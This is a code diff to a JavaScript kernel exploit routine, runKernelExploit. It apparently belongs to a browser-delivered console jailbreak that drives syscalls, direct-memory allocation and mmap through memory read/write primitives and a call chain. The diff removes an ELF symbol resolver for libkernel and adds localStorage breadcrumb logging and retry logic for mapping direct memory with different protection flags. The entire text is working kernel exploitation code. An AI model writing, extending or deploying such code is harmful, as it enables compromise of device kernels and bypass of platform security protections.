@@ -75,7 +75,9 @@ export async function runKernelExploit(p, chain, log) {
     p.write8(req.add32(0x10), new int64(PAGE, 0));       // len
     p.write8(req.add32(0x18), new int64(PAGE, 0));       // align
     p.write4(req.add32(0x20), GARLIC);
+    try { localStorage.setItem("gcib_crumb", "dmem ioctl enter"); } catch (e) {}
     const r = await sys(SYS_IOCTL, dmfd, DMEM_ALLOC, req);
+    try { localStorage.setItem("gcib_crumb", "dmem ioctl done r=" + r); } catch (e) {}
     if (r < 0) return new int64(0xffffffff, 0xffffffff);
     return p.read8(req);
   };
@@ -88,159 +90,30 @@ export async function runKernelExploit(p, chain, log) {
   if (paCmd.hi === 0xffffffff && paCmd.low === 0xffffffff)
     throw new Error("dmem alloc failed");
 
-  const u32le = (s, off) => {
-    let v = 0;
-    for (let i = 0; i < 4 && off + i < s.length; i++)
-      v |= s.charCodeAt(off + i) << (i * 8);
-    return v >>> 0;
-  };
-  const findDynsym = (names) => {
-    const out = {};
-    for (const n of names) out[n] = null;
-    try {
-      const base = p.libKernelBase;
-      if (p.read4(base) !== 0x464c457f) { say("ELF magic mismatch at libKernelBase"); return out; }
-      const phoff = p.read8(base.add32(0x20)).low >>> 0;
-      const phentsize = p.read2(base.add32(0x36));
-      const phnum = p.read2(base.add32(0x38));
-      if (!phnum || phnum > 256 || phentsize < 0x38) return out;
-      const phEndApprox = phoff + phnum * phentsize;
-      let span = 0, dynOff = -1, execLo = 0, execHi = 0;
-      for (let i = 0; i < phnum; i++) {
-        const off = phoff + i * phentsize;
-        if (phEndApprox > 0x100000 || off + 0x38 > 0x100000) break;
-        const ph = base.add32(off);
-        const type = p.read4(ph) >>> 0;
-        const flags = p.read4(ph.add32(4)) >>> 0;
-        const vaddr = p.read8(ph.add32(0x10));
-        const memsz = p.read8(ph.add32(0x28));
-        if (vaddr.hi !== 0 || memsz.hi !== 0) continue;
-        const endOff = (vaddr.low >>> 0) + (memsz.low >>> 0);
-        if (type === 1) { // PT_LOAD
-          if (endOff > span && endOff < 0x10000000) span = endOff;
-          if ((flags & 1) !== 0) { execLo = vaddr.low >>> 0; execHi = endOff; }
-        } else if (type === 2) { // PT_DYNAMIC
-          dynOff = vaddr.low >>> 0;
-        }
-      }
-      if (!span || dynOff < 0) return out;
-      const relOff = (v) => {
-        if (v.hi === 0 && (v.low >>> 0) < span) return v.low >>> 0;
-        const borrow = (v.low >>> 0) < (base.low >>> 0) ? 1 : 0;
-        const dHi = (v.hi - base.hi - borrow) >>> 0;
-        if (dHi === 0) {
-          const o = (v.low - base.low) >>> 0;
-          if (o < span) return o;
-        }
-        return -1;
-      };
-      if (dynOff + 16 > span) return out;
-      let strOff = -1, strSz = 0, symOff = -1, hashOff = -1, gnuOff = -1;
-      for (let j = 0; j < 8192; j++) {
-        const entOff = dynOff + j * 16;
-        if (entOff + 16 > span) break;
-        const ent = base.add32(entOff);
-        const tag = p.read8(ent);
-        if (tag.hi === 0 && tag.low === 0) break;
-        const val = p.read8(ent.add32(8));
-        if (tag.hi !== 0) continue;
-        if (tag.low === 5) strOff = relOff(val);
-        else if (tag.low === 6) symOff = relOff(val);
-        else if (tag.low === 4) hashOff = relOff(val);
-        else if (tag.low === 0x6ffffef5) gnuOff = relOff(val);
-        else if (tag.low === 10 && val.hi === 0) strSz = val.low >>> 0;
-      }
-      if (strOff < 0 || symOff < 0 || strSz < 16 || strOff + strSz > span)
-        return out;
-      const maxByMap = Math.floor((span - symOff) / 24);
-      let nchain = 0;
-      if (hashOff >= 0 && hashOff + 8 <= span) {
-        nchain = Math.min(p.read4(base.add32(hashOff + 4)) >>> 0, maxByMap);
-      } else if (gnuOff >= 0 && gnuOff + 16 <= span) {
-        const nbuckets = p.read4(base.add32(gnuOff)) >>> 0;
-        const symoffset = p.read4(base.add32(gnuOff + 4)) >>> 0;
-        const bloomSize = p.read4(base.add32(gnuOff + 8)) >>> 0;
-        const bucketsOff = gnuOff + 16 + bloomSize * 8;
-        if (nbuckets > 0x100000 || bloomSize > 0x100000 || bucketsOff + nbuckets * 4 > span)
-          return out;
-        const chainBaseOff = bucketsOff + nbuckets * 4;
-        let maxIdx = 0;
-        for (let b = 0; b < nbuckets; b++) {
-          let idx = p.read4(base.add32(bucketsOff + b * 4)) >>> 0;
-          if (idx < symoffset || idx > maxByMap) continue;
-          for (let step = 0; step < 256; step++) {
-            const cOff = chainBaseOff + (idx - symoffset) * 4;
-            if (cOff + 4 > span || cOff < chainBaseOff) break;
-            const val = p.read4(base.add32(cOff)) >>> 0;
-            if (idx > maxIdx) maxIdx = idx;
-            if (val & 1) break;
-            idx++;
-            if (idx > maxByMap) break;
-          }
-        }
-        nchain = Math.min(maxIdx + 1, maxByMap);
-      }
-      if (!nchain || execHi <= execLo) return out;
-      say("dynsym nchain=" + nchain + " strSz=" + strSz);
-      const want = {};
-      for (const n of names) want[n] = { p4: u32le(n, 0), found: null };
-      let remaining = names.length;
-      for (let i = 0; i < nchain && remaining > 0; i++) {
-        const sym = base.add32(symOff + i * 24);
-        const stName = p.read4(sym) >>> 0;
-        if (stName >= strSz || stName + 64 >= strSz) continue;
-        const first4 = p.read4(base.add32(strOff + stName)) >>> 0;
-        for (const n of names) {
-          const w = want[n];
-          if (w.found || first4 !== w.p4) continue;
-          if (stName + n.length >= strSz) continue;
-          let ok = true;
-          const namePtr = base.add32(strOff + stName);
-          for (let k = 0; k < n.length; k++) {
-            if (p.read1(namePtr.add32(k)) !== n.charCodeAt(k)) { ok = false; break; }
-          }
-          if (!ok || p.read1(namePtr.add32(n.length)) !== 0) continue;
-          if (p.read2(sym.add32(6)) === 0) continue; // st_shndx: skip UND
-          const stVal = p.read8(sym.add32(8));
-          if (stVal.hi !== 0) continue;
-          const sv = stVal.low >>> 0;
-          if (sv < execLo || sv >= execHi) continue; // must land in exec segment
-          w.found = base.add32(sv);
-          remaining--;
-        }
-      }
-      for (const n of names) out[n] = want[n].found;
-      return out;
-    } catch (e) {
-      say("dynsym exception: " + e);
-      return out;
-    }
-  };
+  const crumb = (s) => { try { localStorage.setItem("gcib_crumb", s); } catch (e) {} };
+  let prevCrumb = "";
+  try { prevCrumb = localStorage.getItem("gcib_crumb") || ""; } catch (e) {}
+  if (prevCrumb) say("prev run ended at: " + prevCrumb, "info");
+  crumb("after-dmem-allocs");
 
-  say("resolving libkernel symbols (bounded ELF dynsym)...");
-  const syms = findDynsym(["sceKernelMapDirectMemory", "__error"]);
-  say("MapDirectMemory=" + (syms.sceKernelMapDirectMemory ? hex(syms.sceKernelMapDirectMemory) : "null") +
-      " __error=" + (syms.__error ? hex(syms.__error) : "null"));
-  const getErrno = async () => {
-    if (!syms.__error) return -1;
-    const ep = await chain.call(syms.__error);
-    if (!ep || (ep.hi >>> 0) >= 0x8000 || (ep.hi === 0 && (ep.low >>> 0) < 0x10000)) return -1;
-    return p.read4(ep) >>> 0;
-  };
+  try {
+    const maddr = chain.syscalls[SYS_MMAP];
+    const stub = p.read8(maddr);
+    say("SYS_MMAP stub@" + hex(maddr) + " bytes=" + hex(stub));
+  } catch (e) {
+    say("stub read failed: " + e);
+  }
+
   const isBadVa = (va) => !va || (va.hi >>> 0) >= 0x8000 ||
     (va.hi === 0 && (va.low >>> 0) < 0x10000);
 
   const mapDmem = async (pa, label) => {
-    const va0 = await chain.syscall(SYS_MMAP, 0, PAGE, 0x33, MAP_SHARED, dmfd, pa);
-    say(label + " raw mmap prot=0x33 va=" + hex(va0) + " errno=" + (await getErrno()));
-    if (!isBadVa(va0)) return va0;
-    if (syms.sceKernelMapDirectMemory) {
-      const outBuf = p.malloc(0x10, 1);
-      p.write8(outBuf, new int64(0, 0));
-      const rc = await chain.call(syms.sceKernelMapDirectMemory, outBuf, PAGE, 0x33, 0, pa, PAGE);
-      const va = p.read8(outBuf);
-      say(label + " MapDirectMemory rc=" + hex(rc) + " va=" + hex(va));
-      if ((rc.low >>> 0) === 0 && (rc.hi >>> 0) === 0 && !isBadVa(va)) return va;
+    for (const prot of [0x33, PROT_RW]) {
+      crumb("map " + label + " pre-mmap prot=" + prot);
+      const va = await chain.syscall(SYS_MMAP, 0, PAGE, prot, MAP_SHARED, dmfd, pa);
+      crumb("map " + label + " post-mmap prot=" + prot + " va=" + hex(va));
+      say(label + " mmap prot=0x" + prot.toString(16) + " va=" + hex(va));
+      if (!isBadVa(va)) return va;
     }
     return new int64(0xffffffff, 0xffffffff);
   };
